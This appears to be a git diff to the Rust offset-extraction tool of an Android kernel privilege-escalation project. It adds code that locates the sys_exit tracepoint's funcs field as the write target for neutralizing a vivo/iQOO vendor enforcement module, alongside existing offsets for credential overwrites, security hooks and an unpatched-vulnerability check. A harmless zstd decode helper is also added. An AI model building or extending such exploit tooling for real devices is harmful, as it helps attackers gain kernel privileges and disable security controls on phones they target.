+     assert(parsed.misc.kernelsnitch_collisions.value_or(0) == 4);
+     assert(parsed.misc.mm_struct_sz.value_or(0) == 0x400);
+diff --git a/tools/extract_rs/Cargo.lock b/tools/extract_rs/Cargo.lock
+index e59f8a5..46e3645 100644
+--- a/tools/extract_rs/Cargo.lock
++++ b/tools/extract_rs/Cargo.lock
+@@ -904,6 +904,7 @@ dependencies = [
+  "thiserror",
+  "yaxpeax-arch",
+  "yaxpeax-arm",
++ "zstd",
+ ]
+ 
+ [[package]]
+diff --git a/tools/extract_rs/Cargo.toml b/tools/extract_rs/Cargo.toml
+index cd2dda4..4147b54 100644
+--- a/tools/extract_rs/Cargo.toml
++++ b/tools/extract_rs/Cargo.toml
+@@ -17,6 +17,7 @@ clap = { version = "4", features = ["derive"] }
+ serde = { version = "1", features = ["derive"] }
+ serde_json = "1"
+ flate2 = "1"
++zstd = { version = "0.13", default-features = false }
+ regex = "1"
+ yaxpeax-arm = "0.5"
+ yaxpeax-arch = "0.3"
+diff --git a/tools/extract_rs/src/derive.rs b/tools/extract_rs/src/derive.rs
+index 9d32e27..2b74943 100644
+--- a/tools/extract_rs/src/derive.rs
++++ b/tools/extract_rs/src/derive.rs
+@@ -1026,3 +1026,143 @@ pub fn multicast_geometry_btf_only(
+     }
+     geometry
+ }
++
++/// Recover the image offset of `__tracepoint_sys_exit->funcs` — the write
++/// target of the vr.ko neutralization (W1c). The tracepoint struct is a data
++/// symbol and is absent from kallsyms on CONFIG_KALLSYMS_ALL=n kernels, so
++/// derive it from the iterator's code instead: `__traceiter_sys_exit` loads
++/// `tp->funcs` with `adrp xA, <page>` + `ldr xB, [xA, #imm]` and immediately
++/// null-checks the loaded register (the `cbz xB` that guards the probe loop).
++///
++/// Validation gates (all must pass, else Err):
++///   * the adrp+ldr+cbz signature must be found on __traceiter_sys_exit;
++///   * the same signature must be found on __traceiter_sys_enter;
++///   * the two recovered &__tracepoint structs must sit exactly one BTF
++///     `sizeof(struct tracepoint)` apart (sys_enter and sys_exit are emitted
++///     back-to-back by the same trace/events/syscalls.h unit);
++///   * with BTF present, each struct's +funcs member offset must match
++///     BTF `struct tracepoint .funcs`.
++pub fn derive_sys_exit_tp_funcs(
++    kernel: &[u8],
++    symbols: &RelSymbols,
++    sorted_offsets: &[u64],
++    btf: Option<&Btf>,
++) -> Result<u64> {
++    let btf_funcs = btf.and_then(|b| b.field("tracepoint", "funcs"));
++    let btf_tp_size = btf.and_then(|b| b.size("tracepoint"));
++
++    let sys_exit = tracepoint_funcs_field(
++        kernel,
++        symbols,
++        sorted_offsets,
++        "__traceiter_sys_exit",
++        btf_funcs,
++    )?;
++    let sys_enter = tracepoint_funcs_field(
++        kernel,
++        symbols,
++        sorted_offsets,
++        "__traceiter_sys_enter",
++        btf_funcs,
++    )?;
++    // __tracepoint_sys_exit->funcs - __tracepoint_sys_enter->funcs
++    let delta = sys_exit
++        .checked_sub(sys_enter)
++        .ok_or_else(|| ExtractError::new("sys_exit funcs field precedes sys_enter"))?;
++    let size = btf_tp_size.unwrap_or(0x50);
++    if delta != u64::from(size) {
++        return Err(ExtractError::new(format!(
++            "sys_exit/sys_enter tracepoint structs are {delta:#x} apart, expected {size:#x} \
++             (sizeof(struct tracepoint)); refusing to emit sys_exit_tp_funcs"
++        )));
++    }
++    Ok(sys_exit)
++}
++
++/// One tracepoint's `tp->funcs` field address, from its iterator's code.
++fn tracepoint_funcs_field(
++    kernel: &[u8],
++    symbols: &RelSymbols,
++    sorted_offsets: &[u64],
++    iterator: &str,
++    btf_funcs: Option<u32>,
++) -> Result<u64> {
++    let text = disassemble_symbol(kernel, symbols, sorted_offsets, iterator, 0x40)?;
++    let adrp_re = Regex::new(r"(?i)^adrp\s+(x\d+),\s*0x([0-9a-f]+)$").unwrap();
++    let ldr_re = Regex::new(r"(?i)^ldr\s+(x\d+),\s*\[(x\d+),\s*#(0x[0-9a-f]+|\d+)\]$")
++        .unwrap();
++    let cbz_re = Regex::new(r"(?i)^cbz\s+(x\d+),").unwrap();
++
++    // (base register, page base) for every materialized adrp, in order.
++    let adrp_pages: Vec<(String, u64)> = text
++        .iter()
++        .filter_map(|line| adrp_caps_or_none(&adrp_re, line))
++        .collect();
++    for (index, line) in text.iter().enumerate() {
++        let (dest, base, imm) = match ldr_caps_or_none(&ldr_re, line) {
++            Some(caps) => caps,
++            None => continue,
++        };
++        // the ldr base register must come from an adrp that precedes it
++        let page_base = adrp_pages
++            .iter()
++            .take(index)
++            .rev()
++            .find(|(reg, _)| *reg == base)
++            .map(|(_, page)| *page);
++        let page_base = match page_base {
++            Some(page) => page,
++            None => continue,
++        };
++        // the destination register must be null-checked within 2 insns
++        // (the guard in front of the probe loop)
++        let checked = text
++            .iter()
++            .skip(index + 1)
++            .take(2)
++            .any(|l| match cbz_re.captures(l) {
++                Some(caps) => caps[1].eq_ignore_ascii_case(&dest),
++                None => false,
++            });
++        if !checked {
++            continue;
++        }
++        let field = page_base + imm;
++        // BTF corroboration: the struct base must be a plausible kernel
++        // image offset (>= 0x100000, 8-aligned after removing the funcs
++        // member offset).
++        if let Some(funcs_off) = btf_funcs {
++            let struct_base = field
++                .checked_sub(u64::from(funcs_off))
++                .ok_or_else(|| ExtractError::new("funcs field underflows BTF offset"))?;
++            if struct_base < 0x100000 || (field & 7) != 0 {
++                return Err(ExtractError::new(format!(
++                    "implausible tracepoint struct base {struct_base:#x} for {iterator}"
++                )));
++            }
++        }
++        return Ok(field);
++    }
++    Err(ExtractError::new(format!(
++        "no adrp+ldr+cbz funcs-load signature found in {iterator}"
++    )))
++}
++
++fn adrp_caps_or_none(re: &Regex, line: &str) -> Option<(String, u64)> {
++    let caps = re.captures(line)?;
++    let page = u64::from_str_radix(&caps[2], 16).ok()?;
++    Some((caps[1].to_ascii_lowercase(), page))
++}
++
++fn ldr_caps_or_none(re: &Regex, line: &str) -> Option<(String, String, u64)> {
++    let caps = re.captures(line)?;
++    let imm_text = caps[3].replace("0x", "");
++    let imm = u64::from_str_radix(&imm_text, 16)
++        .or_else(|_| caps[3].parse::<u64>())
++        .ok()?;
++    Some((
++        caps[1].to_ascii_lowercase(),
++        caps[2].to_ascii_lowercase(),
++        imm,
++    ))
++}
+diff --git a/tools/extract_rs/src/iomem.rs b/tools/extract_rs/src/iomem.rs
+index 329a94d..2c14e11 100644
+--- a/tools/extract_rs/src/iomem.rs
++++ b/tools/extract_rs/src/iomem.rs
+@@ -90,7 +90,15 @@ pub fn load(provided: Option<&Path>) -> Result<Option<IomemInfo>> {
+         return Ok(Some(parse(&text)));
+     }
+ 
+-    let mut candidates: Vec<PathBuf> = vec![PathBuf::from("/proc/iomem")];
++    /* Raw /proc/iomem describes the machine the extractor RUNS on. That is
++     * the target only on a rooted phone (Android); on a host PC it would
++     * poison kernel_phys_load for any extracted image (seen as a bogus
++     * 0xffff0000 on MTK images). The explicit LSPRIVILEGE_HOME cache is
++     * always device data and stays usable everywhere. */
++    let mut candidates: Vec<PathBuf> = Vec::new();
++    if cfg!(target_os = "android") {
++        candidates.push(PathBuf::from("/proc/iomem"));
++    }
+     if let Ok(home) = std::env::var("LSPRIVILEGE_HOME") {
+         if !home.is_empty() {
+             candidates.push(Path::new(&home).join(".lsprivilege_iomem"));
+diff --git a/tools/extract_rs/src/main.rs b/tools/extract_rs/src/main.rs
+index 13397c3..7dbd390 100644
+--- a/tools/extract_rs/src/main.rs
++++ b/tools/extract_rs/src/main.rs
+@@ -10,6 +10,7 @@ use lsprivilege_extract::boot::{BootImage, MTK_DEFAULT_PHYS_LOAD, MTK_VADDR_BASE
+ use lsprivilege_extract::btf::Btf;
+ use lsprivilege_extract::derive::{
+     PSELECT_ROUTE_NFDS, derive_cred_5x, derive_nf_logger_registration, derive_pselect_layout,
++    derive_sys_exit_tp_funcs,
+     ensure_rtmutex_43499_unpatched, multicast_waiter_off, relative_symbols,
+ };
+ use lsprivilege_extract::error::{ExtractError, Result};
+@@ -535,6 +536,37 @@ fn run(cli: &Cli) -> Result<i32> {
+     if let Some(slot) = derived.get("off_slide_loggers_0_1").copied() {
+         symbol_offsets.insert("off_slide_loggers_0_1".to_string(), Some(slot));
+     }
++
++    // vr.ko guard target. The tracepoint struct is a data symbol: GKI builds
++    // with KALLSYMS_ALL carry it, stripped/vendor kernels may not — then the
++    // disassembly derivation recovers it from __traceiter_sys_exit's code
++    // (adrp+ldr+cbz signature, cross-checked against BTF and the adjacent
++    // sys_enter struct).
++    if symbol_offsets.get("off_vr_sys_exit_tp").copied().flatten().is_none() {
++        match derive_sys_exit_tp_funcs(&boot.kernel, &rel_symbols, &sorted_offsets, btf.as_ref()) {
++            Ok(field) => {
++                let funcs_off = u64::from(btf.as_ref().and_then(|b| b.field("tracepoint", "funcs")).unwrap_or(0x48));
++                let tp = field.checked_sub(funcs_off);
++                if let Some(tp) = tp {
++                    symbol_offsets.insert("off_vr_sys_exit_tp".to_string(), Some(tp));
++                    eprintln!("info: vr_sys_exit_tp={tp:#x} (disassembly derivation; kallsyms lacked the symbol)");
++                }
++            }
++            Err(err) => {
++                eprintln!(
++                    "warning: vr_sys_exit_tp unavailable (kallsyms + disassembly both failed): {err}; the vr guard stays off for this image"
++                );
++            }
++        }
++    }
++    // Legacy single-field transport: the write target itself, emitted both in
++    // the JSON symbols table and the conf offset block.
++    if let Some(tp) = symbol_offsets.get("off_vr_sys_exit_tp").copied().flatten() {
++        let funcs_off = u64::from(
++            btf.as_ref().and_then(|b| b.field("tracepoint", "funcs")).unwrap_or(0x48),
++        );
++        symbol_offsets.insert("off_sys_exit_tp_funcs".to_string(), Some(tp + funcs_off));
++    }
+     let struct_offsets = resolve_structs(btf.as_ref());
+ 
+     let missing: Vec<String> = symbol_offsets
+@@ -725,6 +757,10 @@ fn run(cli: &Cli) -> Result<i32> {
+         let extra_offsets = report::ConfExtraOffsets {
+             empty_zero_page: kallsyms::unique(&symbols, "empty_zero_page")
+                 .and_then(|value| value.checked_sub(base)),
++            sys_exit_tp_funcs: symbol_offsets
++                .get("off_sys_exit_tp_funcs")
++                .copied()
++                .flatten(),
+         };
+         report::render_conf(&report::ConfInputs {
+             release: release_text,
+@@ -773,7 +809,52 @@ fn run(cli: &Cli) -> Result<i32> {
+     Ok(0)
+ }
+ 
++/// One-shot zstd decode used by the app's Kotlin OTA extractor: the pure-Java
++/// decoders either need sun.misc.Unsafe reflection (blocked on newer Android
++/// hidden-API enforcement and crashes with ExceptionInInitializerError) or a
++/// packaged native library, while this binary already carries the zstd crate
++/// compiled for the target. `expected` is the destination-extent size; a
++/// mismatch fails closed.
++fn zstd_decode_main(input_path: &str, output_path: &str, expected: usize) -> i32 {
++    use std::io::Read;
++    let input = match std::fs::read(input_path) {
++        Ok(data) => data,
++        Err(err) => {
++            eprintln!("error: cannot read {input_path}: {err}");
++            return 2;
++        }
++    };
++    let mut decoder = match zstd::Decoder::new(&input[..]) {
++        Ok(decoder) => decoder,
++        Err(err) => {
++            eprintln!("error: not a zstd stream: {err}");
++            return 3;
++        }
++    };
++    let mut out = Vec::with_capacity(expected);
++    if let Err(err) = decoder.read_to_end(&mut out) {
++        eprintln!("error: zstd decode failed: {err}");
++        return 4;
++    }
++    if out.len() != expected {
++        eprintln!("error: zstd output size {} != expected {}", out.len(), expected);
++        return 5;
++    }
++    if let Err(err) = std::fs::write(output_path, &out) {
++        eprintln!("error: cannot write {output_path}: {err}");
++        return 6;
++    }
++    0
++}
++
+ fn main() {
++    /* --zstd-decode <in> <out> <expected>: service mode for the app's OTA
++     * extractor; handled before any profile/boot machinery is touched. */
++    let raw: Vec<String> = std::env::args().collect();
++    if raw.len() == 5 && raw[1] == "--zstd-decode" {
++        let expected = raw[4].parse::<usize>().unwrap_or(usize::MAX);
++        std::process::exit(zstd_decode_main(&raw[2], &raw[3], expected));
++    }
+     let cli = Cli::parse();
+     match run(&cli) {
+         Ok(code) => std::process::exit(code),
+diff --git a/tools/extract_rs/src/report.rs b/tools/extract_rs/src/report.rs
+index 53776d0..2c72c77 100644
+--- a/tools/extract_rs/src/report.rs
++++ b/tools/extract_rs/src/report.rs
+@@ -141,6 +141,7 @@ const CONF_OFFSET_FIELDS: &[&str] = &[
+     "slide_nfulnl_logger",
+     "slide_loggers_0_1",
+     "slide_boot_id",
++    "vr_sys_exit_tp", "sys_exit_tp_funcs",
+ ];
+ 
+ /// Looks up a key in `(key, value)` entries, or `"null"` when absent.
+@@ -157,6 +158,10 @@ fn conf_lookup(entries: &[(String, String)], key: &str) -> String {
+ #[derive(Debug, Clone, Default)]
+ pub struct ConfExtraOffsets {
+     pub empty_zero_page: Option<u64>,
++    /// Image offset of __tracepoint_sys_exit->funcs (the write target the app
++    /// computes as vr_sys_exit_tp + vr_guard.tracepoint_funcs); emitted for the
++    /// legacy single-field transport when both parts resolve.
++    pub sys_exit_tp_funcs: Option<u64>,
+ }
+ 
+ /// The shared 6.x credential template (`credential-6x.conf`), in the bundled
+@@ -263,6 +268,9 @@ fn conf_offsets(
+         ("slide_nfulnl_logger", symbol("off_slide_nfulnl_logger")),
+         ("slide_boot_id", symbol("off_slide_boot_id")),
+         ("slide_loggers_0_1", symbol("off_slide_loggers_0_1")),
++        // Ancillary vr.ko guard: the tracepoint the vendor probe hangs off.
++        ("vr_sys_exit_tp", symbol("off_vr_sys_exit_tp")),
++        ("sys_exit_tp_funcs", extra.sys_exit_tp_funcs.map(|v| v.to_string())),
+     ]
+     .into_iter()
+     .filter_map(|(key, value)| value.map(|value| (key.to_string(), value)))
+@@ -422,6 +430,33 @@ pub fn render_conf(input: &ConfInputs<'_>) -> String {
+         .collect();
+     push_conf_block(&mut lines, "offset", &offset);
+ 
++    // Ancillary vr.ko guard. The gate mirrors recommend_shizuku: it says the
++    // profile enables the behavior; whether vr.ko is on the running device is a
++    // separate decision, taken there. Both facts are per-image and come from
++    // this image's BTF — nothing here reads the kernel release. The layout
++    // travels as a u8, so an offset that does not fit is dropped instead of
++    // being narrowed to a different member; without the layout the guard stays
++    // off (fail closed).
++    if let Some(funcs) = input
++        .structs
++        .get("vr_tracepoint_funcs")
++        .copied()
++        .flatten()
++        .filter(|value| (1..=u8::MAX as u32).contains(value))
++    {
++        let gate = lines
++            .iter()
++            .position(|line| line.starts_with("recommend_shizuku"))
++            .map(|index| index + 1)
++            .unwrap_or(lines.len());
++        lines.insert(gate, "recommend_vr_guard = 1".to_string());
++        push_conf_block(
++            &mut lines,
++            "vr_guard",
++            &[("tracepoint_funcs".to_string(), funcs.to_string())],
++        );
++    }
++
+     lines.join("\n") + "\n"
+ }
+ 
+@@ -452,7 +487,7 @@ pub fn optional_symbols() -> BTreeSet<&'static str> {
+ /// BTF struct fields a kernel may legitimately lack: the 5.15 GKI BTF has no
+ /// `slab` type, so `struct_slab_cache` is missing there. Reported as missing,
+ /// but not failing the extract.
+-const OPTIONAL_STRUCT_FIELDS: &[&str] = &["struct_slab_cache"];
++const OPTIONAL_STRUCT_FIELDS: &[&str] = &["struct_slab_cache", "vr_tracepoint_funcs"];
+ 
+ pub fn optional_struct_fields() -> BTreeSet<&'static str> {
+     OPTIONAL_STRUCT_FIELDS.iter().copied().collect()
+@@ -483,6 +518,50 @@ mod tests {
+         ConfExtraOffsets::default()
+     }
+ 
++    #[test]
++    fn conf_emits_the_vr_guard_only_when_the_layout_fits_the_transport() {
++        let (symbols, base_structs) = conf_fixture();
++        let geometry: Vec<(&'static str, i64)> = vec![("waiter_shift", -2)];
++        let render = |funcs: Option<Option<u32>>| {
++            let mut structs = base_structs.clone();
++            if let Some(value) = funcs {
++                structs.insert("vr_tracepoint_funcs".to_string(), value);
++            }
++            render_conf(&ConfInputs {
++                release: "6.1.145-android14-11-maybe-dirty",
++                phys: None,
++                phys_offset: None,
++                symbols: &symbols,
++                structs: &structs,
++                route: Some("select_stack"),
++                route_geometry: &geometry,
++                cred: &conf_cred_6x(),
++                extra_offsets: &no_extra_offsets(),
++            })
++        };
++        let fitted = render(Some(Some(0x40)));
++        assert!(fitted.contains("recommend_vr_guard = 1"));
++        assert!(fitted.contains("vr_guard {\n  tracepoint_funcs = 64\n}"));
++        /* An offset that cannot travel in the u8 layout is dropped instead of
++         * being narrowed onto a different tracepoint member: guard off. */
++        for bad in [Some(Some(0x140u32)), Some(Some(0)), None] {
++            let out = render(bad);
++            assert!(!out.contains("vr_guard"));
++            assert!(!out.contains("recommend_vr_guard"));
++        }
++    }
++
++    #[test]
++    fn optional_struct_fields_cover_the_vr_guard_layout() {
++        let mut structs: BTreeMap<String, Option<u64>> = BTreeMap::new();
++        structs.insert("task_prio".to_string(), Some(132));
++        structs.insert("vr_tracepoint_funcs".to_string(), None);
++        /* A kernel whose BTF lacks `struct tracepoint` still extracts in every
++         * format: the guard layout is optional, the rest is required. */
++        assert!(super::require_fields(&structs, &super::optional_struct_fields()).is_ok());
++        assert!(super::require_fields(&structs, &BTreeSet::new()).is_err());
++    }
++
+     #[test]
+     fn conf_is_flattened_and_inlines_the_6x_shared_constants() {
+         let (symbols, structs) = conf_fixture();
+@@ -565,6 +644,7 @@ mod tests {
+             cred: &conf_cred_5x(&cred, 176),
+             extra_offsets: &ConfExtraOffsets {
+                 empty_zero_page: Some(47_529_984),
++                ..Default::default()
+             },
+         });
+         assert!(out.contains("multicast_waiter {\n    waiter_off = 96"));
+@@ -695,6 +775,7 @@ mod tests {
+             cred: &[],
+             extra_offsets: &ConfExtraOffsets {
+                 empty_zero_page: None,
++                ..Default::default()
+             },
+         });
+         assert!(out.contains("route {"));
+@@ -883,6 +964,7 @@ mod tests {
+         let cred = conf_cred_5x(&cred5x, 176);
+         let extra = ConfExtraOffsets {
+             empty_zero_page: Some(47_529_984),
++            ..Default::default()
+         };
+         (release.to_string(), symbols, structs, cred, extra)
+     }
+diff --git a/tools/extract_rs/src/symbols.rs b/tools/extract_rs/src/symbols.rs
+index 8c0f77b..75574a9 100644
+--- a/tools/extract_rs/src/symbols.rs
++++ b/tools/extract_rs/src/symbols.rs
+@@ -14,11 +14,19 @@ pub const SYMBOLS: &[(&str, &str)] = &[
+     ("off_security_hook_heads", "security_hook_heads"),
+     ("off_slide_nfulnl_logger", "nfulnl_logger"),
+     ("off_slide_boot_id", "sysctl_bootid"),
++    // Ancillary vr.ko guard (vivo/iQOO): the tracepoint the vendor's
++    // enforcement probe hangs off. Present on every GKI build; the profile gate
++    // and the runtime /proc/modules check decide whether it is acted on.
++    ("off_vr_sys_exit_tp", "__tracepoint_sys_exit"),
+ ];
+ 
+ /// GKI kernels drop some data symbols; unresolved optionals emit 0 and the
+ /// runtime falls back to target.h defaults.
+-pub const OPTIONAL_SYMBOLS: &[&str] = &["off_security_hook_heads"];
++pub const OPTIONAL_SYMBOLS: &[&str] = &[
++    "off_security_hook_heads",
++    // May be absent on stripped or vendor kernels; 0 disables the guard.
++    "off_vr_sys_exit_tp",
++];
+ 
+ /// struct name -> (offset macro, BTF field)
+ pub const STRUCT_FIELDS: &[(&str, &[(&str, &str)])] = &[
+@@ -74,6 +82,15 @@ pub const STRUCT_FIELDS: &[(&str, &[(&str, &str)])] = &[
+             ("seccomp_filter", "filter"),
+         ],
+     ),
++    (
++        // struct tracepoint, for the ancillary vr.ko guard: offsetof(funcs)
++        // moved from 0x40 (6.1) to 0x48 (6.6, which added probestub), so it is
++        // read per image instead of being derived from the release.
++        "tracepoint",
++        &[
++            ("vr_tracepoint_funcs", "funcs"),
++        ],
++    ),
+ ];
+ 
+ pub type ResolvedSymbols = BTreeMap<String, Option<u64>>;
